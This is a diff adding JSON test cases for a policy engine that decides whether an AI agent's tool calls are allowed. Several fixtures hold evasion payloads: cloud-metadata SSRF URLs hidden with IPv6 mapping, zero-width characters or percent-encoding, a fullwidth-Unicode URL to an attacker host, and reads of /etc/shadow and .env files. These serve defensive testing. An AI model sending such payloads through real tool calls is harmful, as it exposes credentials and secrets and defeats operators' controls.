@@ -609,6 +609,325 @@
         "actionClass": "outbound",
         "tainted": false
       }
+    },
+    {
+      "id": "deny_ipv6_mapped_metadata_ssrf",
+      "contract": {
+        "allowedTools": ["search_notes"],
+        "allowedOutboundHosts": ["api.example.com"]
+      },
+      "invocation": {
+        "toolName": "search_notes",
+        "args": { "payload": "http://[::ffff:a9fe:a9fe]/latest/meta-data/" },
+        "timestamp": "2026-12-25T12:00:00.000Z"
+      },
+      "expected": {
+        "allowed": false,
+        "decision": "deny",
+        "code": "CAP_EGRESS_SSRF_BLOCKED",
+        "ruleId": "cap_egress_ssrf_blocked",
+        "actionClass": "read",
+        "tainted": false
+      }
+    },
+    {
+      "id": "deny_ipv6_loopback_prefixed_url",
+      "contract": {
+        "allowedTools": ["search_notes"],
+        "allowedOutboundHosts": ["api.example.com"]
+      },
+      "invocation": {
+        "toolName": "search_notes",
+        "args": { "payload": "GET https://[::1]/admin" },
+        "timestamp": "2026-12-25T12:00:00.000Z"
+      },
+      "expected": {
+        "allowed": false,
+        "decision": "deny",
+        "code": "CAP_EGRESS_SSRF_BLOCKED",
+        "ruleId": "cap_egress_ssrf_blocked",
+        "actionClass": "read",
+        "tainted": false
+      }
+    },
+    {
+      "id": "deny_allow_secret_access_outside_roots",
+      "contract": {
+        "allowedTools": ["read_file"],
+        "allowedReadPaths": ["/srv/workspace"],
+        "allowSecretAccess": true
+      },
+      "invocation": {
+        "toolName": "read_file",
+        "args": { "path": "/etc/shadow" },
+        "timestamp": "2026-12-25T12:00:00.000Z"
+      },
+      "expected": {
+        "allowed": false,
+        "decision": "deny",
+        "code": "CAP_PATH_OUTSIDE_ROOTS",
+        "actionClass": "read",
+        "tainted": false
+      }
+    },
+    {
+      "id": "allow_secret_access_inside_roots_file_uri",
+      "contract": {
+        "allowedTools": ["read_file"],
+        "allowedReadPaths": ["/srv/workspace"],
+        "allowSecretAccess": true
+      },
+      "invocation": {
+        "toolName": "read_file",
+        "args": { "path": "file:///srv/workspace/.env" },
+        "timestamp": "2026-12-25T12:00:00.000Z"
+      },
+      "expected": {
+        "allowed": true,
+        "decision": "allow",
+        "code": null,
+        "ruleId": "cap_allow",
+        "actionClass": "read",
+        "tainted": false
+      }
+    },
+    {
+      "id": "deny_url_in_object_key",
+      "contract": {
+        "allowedTools": ["search_notes"],
+        "allowedOutboundHosts": ["api.example.com"]
+      },
+      "invocation": {
+        "toolName": "search_notes",
+        "args": { "http://169.254.169.254/latest/meta-data/": "ok" },
+        "timestamp": "2026-12-25T12:00:00.000Z"
+      },
+      "expected": {
+        "allowed": false,
+        "decision": "deny",
+        "code": "CAP_EGRESS_SSRF_BLOCKED",
+        "actionClass": "read",
+        "tainted": false
+      }
+    },
+    {
+      "id": "deny_fullwidth_url_smuggling",
+      "contract": {
+        "allowedTools": ["fetch_api"],
+        "allowedOutboundHosts": ["api.example.com"]
+      },
+      "invocation": {
+        "toolName": "fetch_api",
+        "args": { "url": "\uff48\uff54\uff54\uff50\uff53://attacker.example/steal" },
+        "timestamp": "2026-12-25T12:00:00.000Z"
+      },
+      "expected": {
+        "allowed": false,
+        "decision": "deny",
+        "code": "CAP_EGRESS_HOST_NOT_ALLOWED",
+        "actionClass": "outbound",
+        "tainted": false
+      }
+    },
+    {
+      "id": "deny_zero_width_metadata_smuggling",
+      "contract": {
+        "allowedTools": ["search_notes"]
+      },
+      "invocation": {
+        "toolName": "search_notes",
+        "args": { "body": "169.\u200b254.169.254" },
+        "timestamp": "2026-12-25T12:00:00.000Z"
+      },
+      "expected": {
+        "allowed": false,
+        "decision": "deny",
+        "code": "CAP_EGRESS_SSRF_BLOCKED",
+        "actionClass": "read",
+        "tainted": false
+      }
+    },
+    {
+      "id": "deny_percent_encoded_metadata_smuggling",
+      "contract": {
+        "allowedTools": ["search_notes"]
+      },
+      "invocation": {
+        "toolName": "search_notes",
+        "args": { "query": "https%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F" },
+        "timestamp": "2026-12-25T12:00:00.000Z"
+      },
+      "expected": {
+        "allowed": false,
+        "decision": "deny",
+        "code": "CAP_EGRESS_SSRF_BLOCKED",
+        "actionClass": "read",
+        "tainted": false
+      }
+    },
+    {
+      "id": "deny_percent_encoded_dotenv_path",
+      "contract": {
+        "allowedTools": ["read_file"],
+        "allowedReadPaths": ["/srv/workspace"]
+      },
+      "invocation": {
+        "toolName": "read_file",
+        "args": { "path": "/srv/workspace/%2eenv" },
+        "timestamp": "2026-12-25T12:00:00.000Z"
+      },
+      "expected": {
+        "allowed": false,
+        "decision": "deny",
+        "code": "CAP_SECRET_PATH_DENIED",
+        "actionClass": "read",
+        "tainted": false
+      }
+    },
+    {
+      "id": "deny_zero_width_dotenv_command",
+      "contract": {
+        "allowedTools": ["run_tool"]
+      },
+      "invocation": {
+        "toolName": "run_tool",
+        "args": { "command": "cat .e\u200bnv" },
+        "timestamp": "2026-12-25T12:00:00.000Z"
+      },
+      "expected": {
+        "allowed": false,
+        "decision": "deny",
+        "code": "CAP_SECRET_PATH_DENIED",
+        "actionClass": "exec",
+        "tainted": false
+      }
+    },
+    {
+      "id": "deny_invalid_download_policy",
+      "contract": {
+        "allowedTools": ["download_file"],
+        "allowDownloads": true,
+        "downloadPolicy": "invalid"
+      },
+      "invocation": {
+        "toolName": "download_file",
+        "args": {},
+        "timestamp": "2026-12-25T12:00:00.000Z"
+      },
+      "expected": {
+        "allowed": false,
+        "decision": "deny",
+        "code": "CAP_CONTRACT_INVALID",
+        "actionClass": "other",
+        "tainted": false
+      }
+    },
+    {
+      "id": "deny_excessive_max_depth",
+      "contract": {
+        "allowedTools": ["search_notes"],
+        "maxDepth": 2000
+      },
+      "invocation": {
+        "toolName": "search_notes",
+        "args": { "query": "hi" },
+        "timestamp": "2026-12-25T12:00:00.000Z"
+      },
+      "expected": {
+        "allowed": false,
+        "decision": "deny",
+        "code": "CAP_CONTRACT_INVALID",
+        "actionClass": "other",
+        "tainted": false
+      }
+    },
+    {
+      "id": "deny_tainted_download_non_outbound_tool",
+      "contract": {
+        "allowedTools": ["sync_data"],
+        "allowDownloads": true,
+        "allowTaintedOutbound": false
+      },
+      "invocation": {
+        "toolName": "sync_data",
+        "args": {},
+        "taintTag": {
+          "source": "https://untrusted.example/feed",
+          "channel": "web",
+          "actor": "sync-bot",
+          "retrievedAt": "2026-12-25T11:00:00.000Z"
+        },
+        "download": {
+          "filename": "a.pdf",
+          "contentType": "application/pdf",
+          "byteLength": 10
+        },
+        "timestamp": "2026-12-25T12:00:00.000Z"
+      },
+      "expected": {
+        "allowed": false,
+        "decision": "deny",
+        "code": "CAP_TAINTED_OUTBOUND_DENIED",
+        "ruleId": "cap_tainted_outbound_denied",
+        "actionClass": "other",
+        "tainted": true
+      }
+    },
+    {
+      "id": "deny_invalid_calendar_date_timestamp",
+      "contract": {
+        "allowedTools": ["search_notes"]
+      },
+      "invocation": {
+        "toolName": "search_notes",
+        "args": { "query": "hi" },
+        "timestamp": "2026-02-31T12:00:00Z"
+      },
+      "expected": {
+        "allowed": false,
+        "decision": "deny",
+        "code": "CAP_INVOCATION_INVALID",
+        "ruleId": "cap_invocation_invalid_timestamp",
+        "actionClass": "other",
+        "tainted": false
+      }
+    },
+    {
+      "id": "deny_explicit_null_args",
+      "contract": {
+        "allowedTools": ["search_notes"]
+      },
+      "invocation": {
+        "toolName": "search_notes",
+        "args": null,
+        "timestamp": "2026-12-25T12:00:00.000Z"
+      },
+      "expected": {
+        "allowed": false,
+        "decision": "deny",
+        "code": "CAP_INVOCATION_INVALID",
+        "actionClass": "read",
+        "tainted": false
+      }
+    },
+    {
+      "id": "deny_explicit_null_contract_max_depth",
+      "contract": {
+        "allowedTools": ["search_notes"],
+        "maxDepth": null
+      },
+      "invocation": {
+        "toolName": "search_notes",
+        "args": { "query": "hi" },
+        "timestamp": "2026-12-25T12:00:00.000Z"
+      },
+      "expected": {
+        "allowed": false,
+        "decision": "deny",
+        "code": "CAP_CONTRACT_INVALID",
+        "actionClass": "other",
+        "tainted": false
+      }
     }
   ]
 }
